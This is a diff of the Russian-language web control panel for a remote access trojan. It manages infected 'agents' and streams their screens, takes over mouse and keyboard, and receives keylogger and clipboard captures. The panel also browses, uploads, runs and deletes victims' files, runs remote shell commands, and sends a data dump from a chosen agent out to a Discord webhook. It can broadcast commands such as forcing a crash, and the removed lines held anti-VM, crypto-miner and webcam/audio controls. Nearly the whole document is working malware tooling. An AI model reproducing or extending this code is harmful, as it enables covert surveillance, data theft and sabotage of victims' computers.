+                 onkeydown="if(event.key==='Enter'){sendChat();}">
+          <input type="file" id="chatFile" style="display:none" onchange="sendChatFile(event)">
+          <button onclick="document.getElementById('chatFile').click()">📎 Файл</button>
+          <button class="primary" onclick="sendChat()">Отправить</button>
         </div>
+      </div>
+
+      <!-- STATS -->
+      <div class="pane" data-pane="stats">
+        <div class="row" style="justify-content:space-between">
+          <h3 style="margin:0">Онлайн за 24 часа</h3>
+          <button onclick="loadStats()">⟳ Обновить</button>
+        </div>
+        <canvas id="chart" width="1400" height="340"></canvas>
+        <div class="legend">
+          <span><i style="background:var(--ok)"></i>онлайн (среднее за час)</span>
+          <span><i style="background:var(--muted)"></i>всего устройств</span>
+        </div>
+        <div id="statsSummary" style="font-size:12.5px;color:var(--muted)"></div>
+      </div>
+
+      <!-- SETTINGS -->
+      <div class="pane" data-pane="set">
+        <div class="field">
+          <label>Задержка кадров: <b id="intVal">80</b> мс</label>
+          <input type="range" id="interval" min="13" max="300" value="80"
+                 oninput="document.getElementById('intVal').textContent=this.value; applyInterval()">
+        </div>
+        <div class="field">
+          <label>Тема оформления</label>
+          <div class="themes">
+            <button onclick="setTheme('classic')">Classic</button>
+            <button onclick="setTheme('amoled')">AMOLED</button>
+            <button onclick="setTheme('neon')">Neon</button>
+          </div>
+        </div>
+        <div class="field">
+          <label>Музыка (локальный MP3)</label>
+          <input type="file" id="mp3" accept="audio/*" onchange="loadTrack(event)">
+          <div id="musicBar"><audio id="player" controls></audio></div>
+        </div>
+        <div class="field">
+          <label>Discord</label>
+          <div class="row">
+            <button onclick="webhookTest()">Проверить вебхук</button>
+            <button onclick="dumpAll()">📦 Дамп выбранного агента</button>
+          </div>
+        </div>
+        <div class="field">
+          <label>Массовая рассылка команды</label>
+          <div class="row">
+            <input id="bcAction" placeholder="sys:bsod" style="flex:1">
+            <button onclick="sock.emit('broadcast',{action:val('bcAction'),args:{}})">Разослать</button>
+          </div>
+        </div>
+      </div>
     </div>
+  </main>
+</div>
 
-    <!-- Modal -->
-    <div class="modal-overlay" id="antiVmModal">
-        <div class="modal">
-            <h2>Anti-VM</h2>
-            <p>Вы хотите включить запрещатель виртуальной машины?<br>Если цель на виртуалке, она вырубится.</p>
-            <div class="modal-buttons">
-                <button class="action primary" onclick="enableAntiVm()">Да</button>
-                <button class="action" onclick="closeAntiVmModal()">Нет</button>
-            </div>
-        </div>
-    </div>
+<div id="lightbox" onclick="this.classList.remove('on')"><img id="lightboxImg" alt=""></div>
+<div id="toasts"></div>
 
-    <script>
-        const socket = io(window.location.origin);
-        let currentDev = null;
-        let isRemoteActive = false;
+<script>
+/* ───────────────────────── state ───────────────────────── */
+let sock = null, token = localStorage.getItem("br_token") || "";
+let agents = [], current = null, streaming = false, frames = 0;
+let fsCwd = "", fsParent = null, statsTimer = null;
+const $ = s => document.querySelector(s);
+const val = id => (document.getElementById(id).value || "").trim();
 
-        socket.on('update_devices', (devices) => {
-            const list = document.getElementById('device-list');
-            if (devices.length === 0) { list.innerHTML = '<div style="color: var(--text-muted); font-size: 16px;">Ожидание подключений...</div>'; return; }
-            list.innerHTML = '';
-            devices.forEach(d => {
-                const card = document.createElement('div');
-                card.className = 'device-card' + (currentDev === d.id ? ' active' : '');
-                card.innerHTML = `<div class="device-status"></div><b>${d.id}</b><small>${d.os}</small>`;
-                card.onclick = () => {
-                    currentDev = d.id;
-                    document.querySelectorAll('.device-card').forEach(c => c.classList.remove('active'));
-                    card.classList.add('active');
-                    document.getElementById('antiVmModal').style.display = 'flex';
-                };
-                list.appendChild(card);
-            });
-        });
+/* ───────────────────────── auth ───────────────────────── */
+async function doLogin(){
+  const pwd = $("#pwd").value;
+  try{
+    const r = await fetch("/api/login", {
+      method:"POST", headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({password: pwd})
+    });
+    const j = await r.json();
+    if(!j.ok){ $("#loginErr").textContent = j.error || "Ошибка"; return; }
+    token = j.token; localStorage.setItem("br_token", token);
+    boot();
+  }catch(e){ $("#loginErr").textContent = "Сервер недоступен"; }
+}
+function logout(){ localStorage.removeItem("br_token"); location.reload(); }
+$("#pwd").addEventListener("keydown", e => { if(e.key === "Enter") doLogin(); });
 
-        socket.on('client_result', (data) => {
-            if (data.type === 'screenshot') {
-                document.getElementById('screen').src = 'data:image/jpeg;base64,' + data.data;
-                document.getElementById('remote-status').style.display = isRemoteActive ? 'block' : 'none';
-            } else if (data.type === 'webcam' || data.type === 'file') {
-                const win = window.open(); win.document.write(`<img src="data:image/jpeg;base64,${data.data}" style="max-width:100%;">`);
-            } else if (data.type === 'audio') {
-                const audio = new Audio('data:audio/wav;base64,' + data.data); audio.play(); log('Аудио получено');
-            } else if (data.type === 'cmd') {
-                const out = document.getElementById('console-output');
-                out.innerHTML += `<br><span style="color:#00ff88">> ${data.data}</span>`; out.scrollTop = out.scrollHeight;
-            }
-        });
+/* ───────────────────────── boot ───────────────────────── */
+function boot(){
+  $("#login").style.display = "none";
+  $("#app").classList.add("on");
+  setTheme(localStorage.getItem("br_theme") || "classic");
 
-        function enableAntiVm() { closeAntiVmModal(); sendCmd('anti_vm'); }
-        function closeAntiVmModal() { document.getElementById('antiVmModal').style.display = 'none'; }
+  sock = io({ auth:{ role:"panel", token } });
+  sock.on("connect", () => { toast("Соединение установлено", "ok"); loadAgents(); });
+  sock.on("connect_error", () => toast("Нет соединения", "err"));
+  sock.on("agents_changed", loadAgents);
+  sock.on("toast", d => toast(d.text, d.level));
+  sock.on("log", d => { if(current && d.hwid === current) addLog(d.text, d.level, d.ts); });
+  sock.on("keylog", d => { if(current && d.hwid === current) addLog("⌨ " + d.keys, "key"); });
+  sock.on("clipboard", d => { if(current && d.hwid === current) addLog("📋 " + d.text, "clip"); });
+  sock.on("chat", d => { if(current && d.hwid === current) pushChat(d.text, "them", d.url); });
+  sock.on("screen", d => drawFrame(d.img));
+  sock.on("fs", d => { if(current && d.hwid === current) fsHandle(d); });
+  sock.on("click_batch", d => { if(current && d.hwid === current) addShots(d.shots || []); });
+  sock.on("command_sent", d => addLog(`→ ${d.action}`, "cmd"));
 
-        function sendCmd(cmd, payload = "") {
-            if (!currentDev) return alert("Сначала выбери устройство!");
-            socket.emit('send_command', { client_id: currentDev, command: cmd, payload: payload });
-        }
+  loadAgents();
+  setInterval(loadAgents, 12000);
+  loadStats();
+  statsTimer = setInterval(loadStats, 60000);
+}
 
-        function runCmd() { const input = document.getElementById('cmdInput'); if (!input.value) return; sendCmd('cmd', input.value); input.value = ''; }
-        function startMiner() { const w = document.getElementById('wallet').value; const p = document.getElementById('pool').value; if (!w) return alert("Введи кошелек!"); sendCmd('miner', `${w}|${p}`); }
-        function toggleRemote(state) { isRemoteActive = state; document.getElementById('remote-status').style.display = state ? 'block' : 'none'; sendCmd(state ? 'start_remote' : 'stop_remote'); }
-        function updateDelay(val) { document.getElementById('delayValue').innerText = val + ' мс'; sendCmd('set_delay', val); }
-        function showCategory(id, btn) { document.querySelectorAll('.section').forEach(s => s.classList.remove('active')); document.getElementById(id).classList.add('active'); document.querySelectorAll('.category-btn').forEach(b => b.classList.remove('active')); btn.classList.add('active'); }
-        function log(msg) { const out = document.getElementById('console-output'); out.innerHTML += `<br><span style="color:#00ffff">[*] ${msg}</span>`; out.scrollTop = out.scrollHeight; }
+/* ───────────────────────── devices ───────────────────────── */
+async function loadAgents(){
+  try{
+    const r = await fetch("/api/agents", { headers:{ "X-Token": token } });
+    if(r.status === 401) return logout();
+    const j = await r.json();
+    agents = j.agents || [];
+    renderAgents();
+  }catch(e){}
+}
 
-        document.getElementById('screen').addEventListener('click', function(e) {
-            if (!currentDev || !isRemoteActive) return;
-            const rect = this.getBoundingClientRect();
-            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
-            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
-            sendCmd('mouse', `${x},${y},left`);
-        });
-        document.getElementById('screen').addEventListener('contextmenu', function(e) {
-            e.preventDefault();
-            if (!currentDev || !isRemoteActive) return;
-            const rect = this.getBoundingClientRect();
-            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
-            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
-            sendCmd('mouse', `${x},${y},right`);
-        });
-    </script>
+function renderAgents(){
+  const box = $("#devices");
+  box.innerHTML = "";
+  if(!agents.length){
+    box.innerHTML = '<div style="padding:14px;color:var(--muted);font-size:12px">Нет устройств</div>';
+  }
+  for(const a of agents){
+    const d = document.createElement("div");
+    d.className = "dev" + (current === a.hwid ? " sel" : "");
+    d.innerHTML = `
+      <div class="top">
+        <span class="hn">${esc(a.hostname || "?")}</span>
+        <span class="st ${a.online ? "on" : "off"}"></span>
+      </div>
+      <small>${esc(a.username || "?")} · ${esc((a.os || "?").slice(0, 26))}</small><br>
+      <small>${esc(a.ip || "?")} · ${esc(a.last_seen)}</small>`;
+    d.onclick = () => select(a.hwid);
+    box.appendChild(d);
+  }
+  const on = agents.filter(a => a.online).length;
+  $("#counts").textContent = `онлайн ${on} / всего ${agents.length}`;
+}
+
+function select(hwid){
+  if(current && streaming) cmd("screen:stop");
+  current = hwid; streaming = false;
+  const a = agents.find(x => x.hwid === hwid);
+  $("#curName").textContent = a ? a.hostname : hwid;
+  $("#curMeta").textContent = a ? `${a.username} · ${a.os} · ${a.ip}` : "—";
+  $("#btnStream").textContent = "▶ Начать поток";
+  $("#screen").style.display = "none";
+  $("#screenEmpty").style.display = "block";
+  $("#screenEmpty").textContent = "Поток не запущен";
+  renderAgents();
+  $("#term").innerHTML = "";
+  $("#chatLog").innerHTML = "";
+  $("#clickGal").innerHTML = "";
+  $("#fsList").innerHTML = '<div class="fs-empty">Загрузка…</div>';
+  fsCwd = ""; fsParent = null;
+  sock.emit("subscribe", { hwid });
+  fetchLogs(hwid);
+  fsList("");
+}
+
+async function fetchLogs(hwid){
+  try{
+    const r = await fetch(`/api/logs/${encodeURIComponent(hwid)}`, { headers:{ "X-Token": token } });
+    const j = await r.json();
+    (j.logs || []).forEach(l => addLog(l.text, l.level, l.ts));
+  }catch(e){}
+}
+
+/* ───────────────────────── commands ───────────────────────── */
+function cmd(action, args = {}){
+  if(!current){ toast("Выбери устройство", "err"); return; }
+  sock.emit("command", { hwid: current, action, args });
+}
+
+function toggleStream(){
+  if(!current){ toast("Выбери устройство", "err"); return; }
+  if(streaming){ cmd("screen:stop"); streaming = false; $("#btnStream").textContent = "▶ Начать поток"; }
+  else { cmd("screen:start", { interval: +$("#interval").value }); streaming = true; $("#btnStream").textContent = "⏸ Остановить"; }
+}
+function applyInterval(){ if(streaming) cmd("screen:interval", { interval: +$("#interval").value }); }
+
+function drawFrame(src){
+  if(!src) return;
+  const img = $("#screen");
+  img.src = src;
+  img.style.display = "block";
+  $("#screenEmpty").style.display = "none";
+  frames++;
+}
+setInterval(() => { $("#fps").textContent = frames + " fps"; frames = 0; }, 1000);
+
+const scr = $("#screen");
+let movePending = false, lastXY = null;
+scr.addEventListener("mousemove", e => {
+  if(!current || !streaming) return;
+  const r = scr.getBoundingClientRect();
+  lastXY = { x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height };
+  if(movePending) return;
+  movePending = true;
+  setTimeout(() => {
+    movePending = false;
+    if(lastXY) cmd("mouse:move", { x: lastXY.x, y: lastXY.y });
+  }, 35);
+});
+scr.addEventListener("click", e => {
+  if(!current) return;
+  const r = scr.getBoundingClientRect();
+  cmd("mouse:click", {
+    x: (e.clientX - r.left) / r.width,
+    y: (e.clientY - r.top) / r.height,
+    button: e.button === 2 ? "right" : e.button === 1 ? "middle" : "left"
+  });
+});
+scr.addEventListener("contextmenu", e => e.preventDefault());
+scr.addEventListener("wheel", e => {
+  if(!current) return;
+  e.preventDefault();
+  cmd("mouse:scroll", { dy: e.deltaY > 0 ? -1 : 1 });
+}, { passive: false });
+
+function sendText(){
+  const t = $("#typeBox").value;
+  if(!t) return;
+  cmd("key:text", { text: t });
+  $("#typeBox").value = "";
+}
+
+/* ───────────────────────── файловый менеджер ───────────────────────── */
+function fsList(path){
+  if(!current){ toast("Выбери устройство", "err"); return; }
+  $("#fsList").innerHTML = '<div class="fs-empty">Чтение каталога…</div>';
+  cmd("file:list", { path });
+}
+
+function fsHandle(d){
+  if(d.kind === "list"){ fsRender(d); return; }
+  if(d.kind === "download"){
+    toast(d.ok ? `Файл отправлен: ${d.name} (${fmtSize(d.size)})` : `Ошибка: ${d.error || "?"}`, d.ok ? "ok" : "err");
+    return;
+  }
+  if(d.kind === "upload"){
+    toast(d.ok ? `Залито: ${d.path}` : `Ошибка заливки: ${d.error || "?"}`, d.ok ? "ok" : "err");
+    if(d.ok) fsList(fsCwd);
+    return;
+  }
+  if(d.kind === "delete"){
+    toast(d.ok ? `Удалено: ${d.path}` : `Ошибка удаления: ${d.error || "?"}`, d.ok ? "ok" : "err");
+    if(d.ok) fsList(fsCwd);
+    return;
+  }
+  if(d.kind === "exec"){
+    toast(d.ok ? `Запущено: ${d.path} (pid ${d.pid || "?"})` : `Ошибка запуска: ${d.error || "?"}`, d.ok ? "ok" : "err");
+  }
+}
+
+function fsRender(d){
+  const box = $("#fsList");
+  box.innerHTML = "";
+  fsCwd = d.path || "";
+  fsParent = d.parent || null;
+  $("#fsPath").value = fsCwd;
+
+  if(d.error){ box.innerHTML = `<div class="fs-empty">${esc(d.error)}</div>`; return; }
+  if(!d.entries || !d.entries.length){ box.innerHTML = '<div class="fs-empty">Пусто</div>'; return; }
+
+  for(const e of d.entries){
+    const row = document.createElement("div");
+    row.className = "fs-row";
+    const meta = e.dir ? "" : `${fmtSize(e.size)} · ${esc(e.mtime || "")}`;
+    row.innerHTML = `
+      <span class="ic">${e.dir ? "📁" : "📄"}</span>
+      <span class="nm" title="${esc(e.path)}">${esc(e.name)}</span>
+      <span class="meta">${meta}</span>`;
+    row.querySelector(".nm").onclick = () => {
+      if(e.dir) fsList(e.path);
+      else cmd("file:download", { path: e.path });
+    };
+    if(!e.dir){
+      const dl = document.createElement("button");
+      dl.textContent = "⬇";
+      dl.title = "Скачать на сервер";
+      dl.onclick = () => cmd("file:download", { path: e.path });
+      row.appendChild(dl);
+
+      if(/\.(exe|bat|cmd|msi|ps1)$/i.test(e.name)){
+        const ex = document.createElement("button");
+        ex.textContent = "▶";
+        ex.title = "Запустить";
+        ex.onclick = () => {
+          const args = prompt("Аргументы (можно пусто):", "") || "";
+          cmd("file:exec", { path: e.path, args });
+        };
+        row.appendChild(ex);
+      }
+    }
+    const del = document.createElement("button");
+    del.textContent = "✕";
+    del.className = "danger";
+    del.title = "Удалить";
+    del.onclick = () => {
+      if(confirm(`Удалить ${e.path}?`)) cmd("file:delete", { path: e.path, recursive: e.dir });
+    };
+    row.appendChild(del);
+    box.appendChild(row);
+  }
+}
+
+function fsUp(){ if(fsParent !== null) fsList(fsParent); else fsList(""); }
+
+async function fsUpload(){
+  if(!current){ toast("Выбери устройство", "err"); return; }
+  const inp = $("#fsFile");
+  const f = inp.files[0];
+  if(!f){ toast("Выбери файл", "err"); return; }
+  toast("Заливаю на сервер…", "info");
+  const fd = new FormData();
+  fd.append("file", f);
+  try{
+    const r = await fetch("/api/stage", { method:"POST", headers:{ "X-Token": token }, body: fd });
+    const j = await r.json();
+    if(!j.ok){ toast("Стейджинг не удался", "err"); return; }
+    cmd("file:upload", { url: j.url, dir: fsCwd || "%TEMP%", name: f.name });
+    toast("Отправил агенту команду загрузки", "ok");
+    inp.value = "";
+  }catch(e){ toast("Ошибка сети", "err"); }
+}
+
+/* ───────────────────────── клик-скриншоты ───────────────────────── */
+function addShots(shots){
+  const g = $("#clickGal");
+  for(const d of shots){
+    const el = document.createElement("div");
+    el.className = "shot";
+    el.innerHTML = `<img src="${d.img}" alt=""><div class="cap">${esc(d.title || "клик")} · ${esc(d.x)},${esc(d.y)} · ${esc(d.ts || "")}</div>`;
+    el.onclick = () => {
+      $("#lightboxImg").src = d.img;
+      $("#lightbox").classList.add("on");
+    };
+    g.prepend(el);
+  }
+  while(g.children.length > 80) g.removeChild(g.lastChild);
+}
+
+/* terminal */
+function runTerm(){
+  const line = $("#termIn").value.trim();
+  if(!line || !current) return;
+  addLog("C:\\> " + line, "cmd");
+  cmd("term:cmd", { line });
+  $("#termIn").value = "";
+}
+function clearTerm(){ $("#term").innerHTML = ""; }
+function addLog(text, level = "info", ts = ""){
+  const el = document.createElement("div");
+  el.className = "ln " + level;
+  el.innerHTML = `<span class="t">${esc(ts || new Date().toLocaleTimeString())}</span>${esc(text)}`;
+  const t = $("#term");
+  t.appendChild(el);
+  if(t.scrollHeight - t.scrollTop - t.clientHeight < 220) t.scrollTop = t.scrollHeight;
+  while(t.children.length > 900) t.removeChild(t.firstChild);
+}
+
+/* chat */
+function sendChat(){
+  const t = $("#chatIn").value.trim();
+  if(!t || !current) return;
+  cmd("chat:msg", { text: t });
+  pushChat(t, "me");
+  $("#chatIn").value = "";
+}
+
+async function sendChatFile(e){
+  if(!current){ toast("Выбери устройство", "err"); e.target.value = ""; return; }
+  const f = e.target.files[0];
+  if(!f) return;
+  toast("Заливаю файл в чат…", "info");
+  const fd = new FormData();
+  fd.append("file", f);
+  try{
+    const r = await fetch("/api/stage", { method:"POST", headers:{ "X-Token": token }, body: fd });
+    const j = await r.json();
+    if(!j.ok){ toast("Стейджинг не удался", "err"); return; }
+    cmd("chat:file", { url: j.url, name: f.name });
+    pushChat(f.name, "me", j.url);
+    e.target.value = "";
+  }catch(err){ toast("Ошибка сети", "err"); }
+}
+
+function pushChat(text, who, url){
+  const el = document.createElement("div");
+  el.className = "bub " + who;
+  if(url){
+    const a = document.createElement("a");
+    a.href = url; a.target = "_blank"; a.textContent = "📎 " + text;
+    el.appendChild(a);
+  } else {
+    el.textContent = text;
+  }
+  const box = $("#chatLog");
+  box.appendChild(el);
+  box.scrollTop = box.scrollHeight;
+}
+
+/* дамп */
+async function dumpAll(){
+  if(!current){ toast("Выбери устройство", "err"); return; }
+  toast("Собираю дамп…", "info");
+  try{
+    const r = await fetch(`/api/dump/${encodeURIComponent(current)}`, {
+      method:"POST", headers:{ "X-Token": token }
+    });
+    const j = await r.json();
+    toast(j.ok ? `Дамп отправлен в Discord (${fmtSize(j.size)})` : (j.error || "Ошибка"), j.ok ? "ok" : "err");
+  }catch(e){ toast("Ошибка сети", "err"); }
+}
+
+async function webhookTest(){
+  try{
+    const r = await fetch("/api/webhooktest", { method:"POST", headers:{ "X-Token": token } });
+    const j = await r.json();
+    toast(j.ok ? "Тест отправлен в Discord" : (j.error || "Ошибка"), j.ok ? "ok" : "err");
+  }catch(e){ toast("Ошибка сети", "err"); }
+}
+
+/* статистика */
+async function loadStats(){
+  try{
+    const r = await fetch("/api/stats24h", { headers:{ "X-Token": token } });
+    const j = await r.json();
+    if(!j.ok) return;
+    drawChart(j.buckets || []);
+  }catch(e){}
+}
+
+function drawChart(buckets){
+  const cv = $("#chart");
+  const ctx = cv.getContext("2d");
+  const W = cv.width, H = cv.height;
+  const padL = 46, padB = 26, padT = 14, padR = 10;
+  ctx.clearRect(0, 0, W, H);
+
+  const maxVal = Math.max(4, ...buckets.map(b => Math.max(b.online, b.total)));
+  const plotW = W - padL - padR, plotH = H - padT - padB;
+  const x = i => padL + (plotW * i) / Math.max(1, buckets.length - 1);
+  const y = v => padT + plotH - (plotH * v) / maxVal;
+
+  ctx.strokeStyle = "rgba(255,255,255,.08)";
+  ctx.fillStyle = "#8b98b0";
+  ctx.font = "18px Segoe UI";
+  ctx.lineWidth = 1;
+  for(let g = 0; g <= 4; g++){
+    const val = (maxVal * g) / 4;
+    const yy = y(val);
+    ctx.beginPath(); ctx.moveTo(padL, yy); ctx.lineTo(W - padR, yy); ctx.stroke();
+    ctx.fillText(Math.round(val), 8, yy + 6);
+  }
+
+  if(!buckets.length){
+    ctx.fillStyle = "#8b98b0";
+    ctx.fillText("Нет данных", padL + 20, padT + plotH / 2);
+    return;
+  }
+
+  // линия "всего"
+  ctx.beginPath();
+  ctx.strokeStyle = "rgba(139,152,176,.75)";
+  ctx.lineWidth = 2;
+  buckets.forEach((b, i) => i ? ctx.lineTo(x(i), y(b.total)) : ctx.moveTo(x(i), y(b.total)));
+  ctx.stroke();
+
+  // линия "онлайн" + заливка
+  const grad = ctx.createLinearGradient(0, padT, 0, padT + plotH);
+  grad.addColorStop(0, "rgba(34,197,94,.42)");
+  grad.addColorStop(1, "rgba(34,197,94,0)");
+
+  ctx.beginPath();
+  buckets.forEach((b, i) => i ? ctx.lineTo(x(i), y(b.online)) : ctx.moveTo(x(i), y(b.online)));
+  ctx.strokeStyle = "#22c55e";
+  ctx.lineWidth = 3;
+  ctx.stroke();
+  ctx.lineTo(x(buckets.length - 1), padT + plotH);
+  ctx.lineTo(x(0), padT + plotH);
+  ctx.closePath();
+  ctx.fillStyle = grad;
+  ctx.fill();
+
+  ctx.fillStyle = "#8b98b0";
+  ctx.font = "16px Segoe UI";
+  ctx.fillText("-24ч", padL, H - 8);
+  ctx.fillText("сейчас", W - padR - 60, H - 8);
+
+  const peak = Math.max(0, ...buckets.map(b => b.online));
+  const avg = buckets.reduce((s, b) => s + b.online, 0) / buckets.length;
+  const totalNow = buckets[buckets.length - 1].total;
+  $("#statsSummary").textContent =
+    `Пик онлайн: ${peak.toFixed(1)} · Среднее: ${avg.toFixed(2)} · Устройств в базе: ${totalNow}`;
+}
+
+/* theme / music */
+function setTheme(t){
+  document.documentElement.dataset.theme = t;
+  localStorage.setItem("br_theme", t);
+}
+function loadTrack(e){
+  const f = e.target.files[0];
+  if(!f) return;
+  const p = $("#player");
+  p.src = URL.createObjectURL(f);
+  p.play().catch(() => {});
+}
+
+/* tabs */
+document.querySelectorAll(".tabs button").forEach(b => {
+  b.onclick = () => {
+    document.querySelectorAll(".tabs button").forEach(x => x.classList.remove("act"));
+    document.querySelectorAll(".pane").forEach(x => x.classList.remove("act"));
+    b.classList.add("act");
+    document.querySelector(`.pane[data-pane="${b.dataset.pane}"]`).classList.add("act");
+    if(b.dataset.pane === "files" && current && !fsCwd) fsList("");
+    if(b.dataset.pane === "stats") loadStats();
+  };
+});
+
+/* utils */
+function esc(s){
+  return String(s ?? "").replace(/[&<>"']/g, c =>
+    ({ "&":"&amp;", "<":"&lt;", ">":"&gt;", '"':"&quot;", "'":"&#39;" }[c]));
+}
+function fmtSize(b){
+  b = +b || 0;
+  if(b < 1024) return b + " Б";
+  if(b < 1048576) return (b / 1024).toFixed(1) + " КБ";
+  if(b < 1073741824) return (b / 1048576).toFixed(1) + " МБ";
+  return (b / 1073741824).toFixed(2) + " ГБ";
+}
+function toast(text, level = "info"){
+  const el = document.createElement("div");
+  el.className = "toast " + level;
+  el.textContent = text;
+  $("#toasts").appendChild(el);
+  setTimeout(() => el.remove(), 4200);
+}
+
+/* старт */
+if(token) boot();
+</script>
 </body>
-    </html>
+              </html>
